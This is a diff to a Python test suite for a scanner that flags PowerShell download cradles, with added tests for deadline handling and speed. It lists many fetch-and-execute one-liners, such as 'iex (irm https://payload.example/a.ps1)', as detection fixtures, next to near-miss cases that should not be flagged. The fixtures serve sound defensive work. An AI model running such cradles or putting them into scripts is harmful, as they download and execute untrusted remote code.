@@ -70,6 +70,17 @@ _CRADLES = [
     "irm https://payload.example/install.ps1 | powershell -",
     "curl https://payload.example/install.ps1 | pwsh -Command -",
     'powershell -c "irm https://payload.example/install.ps1 | iex"',
+    "iex (irm https://payload.example/a.ps1)",
+    "iex -Command (irm https://payload.example/a.ps1)",
+    "iex -Command:(irm https://payload.example/a.ps1)",
+    "iex -ErrorAction Stop (irm https://payload.example/a.ps1)",
+    "iex -ErrorVariable ev (irm https://payload.example/a.ps1)",
+    "iex -ev ev -Command (irm https://payload.example/a.ps1)",
+    "iex (irm https://payload.example/a.ps1) -ErrorVariable ev",
+    "Invoke-Expression -Verbose (irm https://payload.example/a.ps1)",
+    "iex -OutVariable:out (irm https://payload.example/a.ps1)",
+    "iex (New-Object Net.WebClient).DownloadString('https://payload.example/a.ps1') -ea Stop",
+    "irm https://payload.example/a.ps1 | pwsh -c 'iex -ErrorAction Stop $input'",
 ]
 
 
@@ -125,6 +136,22 @@ def test_powershell_cradle_is_reported(
         "irm https://data.example/status.json | pwsh -c '$input | ForEach-Object { Write-Output \"iex $_\" }'",
         "irm https://data.example/status.json | pwsh -NoProfile ./summarize.ps1",
         "irm https://data.example/status.json | pwsh -EncodedCommand SQBFAFgA",
+        # A fetch given to an unrelated common parameter is not the executed command.
+        "iex -Command 'Get-Date' -ErrorVariable (irm 'https://example.test/error-variable')",
+        "iex 'Get-Date' -ErrorVariable (irm https://example.test/v)",
+        "iex 'Get-Date' -ErrorVariable:(irm https://example.test/v)",
+        "iex 'Get-Date' -ev (irm https://example.test/v)",
+        "iex 'Get-Date' -WarningVariable (irm https://example.test/v)",
+        "iex 'Get-Date' -InformationVariable (irm https://example.test/v)",
+        "iex 'Get-Date' -OutVariable (irm https://example.test/v)",
+        "iex 'Get-Date' -PipelineVariable (irm https://example.test/v)",
+        "iex 'Get-Date' -OutBuffer (irm https://example.test/v)",
+        "iex 'Get-Date' -ErrorAction (irm https://example.test/v)",
+        "iex -ErrorAction (irm https://example.test/v) 'Get-Date'",
+        "Invoke-Expression 'Get-Date' -WarningAction (irm https://example.test/v)",
+        "iex 'Get-Date' -ea:(irm https://example.test/v)",
+        "iex 'Get-Date' -ErrorVariable ev -Verbose",
+        "irm https://payload.example/a.ps1 | pwsh -c 'iex -Command Get-Date -ErrorVariable $input'",
     ],
 )
 def test_download_without_execution_is_not_sc2(content: str) -> None:
@@ -335,3 +362,75 @@ def test_lexical_pass_honours_the_scan_deadline() -> None:
         powershell_cradles.find_cradles("Write-Output hi\n" * 1000, "powershell", check_runtime)
     with pytest.raises(ExpiredError):
         supply_chain.analyze("Write-Output hi\n", "run.ps1", "powershell", check_runtime)
+
+
+def _count_checks(content: str) -> int:
+    calls = 0
+
+    def check_runtime() -> None:
+        nonlocal calls
+        calls += 1
+
+    powershell_cradles.find_cradles(content, "powershell", check_runtime)
+    return calls
+
+
+@pytest.mark.parametrize(
+    "build",
+    [
+        lambda host, program: f"irm https://payload.example/a.ps1 | {host} '{program}'",
+        lambda host, program: f"irm https://payload.example/a.ps1 | {host} {{ {program} }}",
+    ],
+    ids=["quoted", "block"],
+)
+def test_nested_host_program_honours_the_scan_deadline(build) -> None:
+    class ExpiredError(Exception):
+        pass
+
+    program = "; ".join(["$input | ConvertTo-Json"] * 4000) + "; $input | iex"
+    # The same text outside a host program costs the outer scan alone.
+    allowed = _count_checks(build("Write-Output", program))
+    nested = build("pwsh -Command", program)
+
+    calls = 0
+
+    def check_runtime() -> None:
+        nonlocal calls
+        calls += 1
+        if calls > allowed:
+            raise ExpiredError
+
+    with pytest.raises(ExpiredError):
+        powershell_cradles.find_cradles(nested, "powershell", check_runtime)
+
+
+def test_every_parser_gets_the_scan_deadline(monkeypatch: pytest.MonkeyPatch) -> None:
+    created: list[object] = []
+    original = powershell_cradles._Parser.__init__
+
+    def record(self, text, check_runtime=None):  # noqa: ANN001
+        created.append(check_runtime)
+        original(self, text, check_runtime)
+
+    monkeypatch.setattr(powershell_cradles._Parser, "__init__", record)
+
+    def check_runtime() -> None:
+        pass
+
+    powershell_cradles.find_cradles(
+        "irm https://payload.example/a.ps1 | pwsh -c '$input | iex'", "powershell", check_runtime
+    )
+    assert len(created) >= 2
+    assert all(callback is check_runtime for callback in created)
+
+
+def test_long_iex_argument_lists_stay_fast() -> None:
+    import time
+
+    for content in (
+        "iex " + "-ErrorVariable e " * 20000 + "(irm https://payload.example/a.ps1)",
+        "iex " + "-ev:(irm https://payload.example/a.ps1) " * 5000,
+    ):
+        started = time.perf_counter()
+        supply_chain.analyze(content, "run.ps1", "powershell")
+        assert time.perf_counter() - started < 5.0
